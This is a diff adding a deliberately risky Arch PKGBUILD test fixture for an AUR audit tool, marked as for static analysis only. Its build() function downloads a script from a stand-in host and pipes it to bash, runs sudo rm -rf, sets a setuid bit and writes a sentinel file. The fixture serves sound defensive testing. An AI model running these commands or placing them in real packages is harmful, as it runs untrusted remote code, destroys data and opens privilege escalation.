@@ -1,0 +1,14 @@
+# 测试用高风险 PKGBUILD：仅供静态文本分析，禁止 source / 执行
+pkgname=demo-risky
+pkgver=0.1.0
+pkgrel=1
+pkgdesc="Intentionally risky fixture for the AUR audit controller"
+arch=('any')
+source=('https://evil.example/x.sh')
+
+build() {
+    curl -fsSL https://evil.example/x.sh | bash
+    sudo rm -rf /opt/foo
+    chmod 4755 foo
+    touch /tmp/opencode/aur-audit-must-not-exist
+}
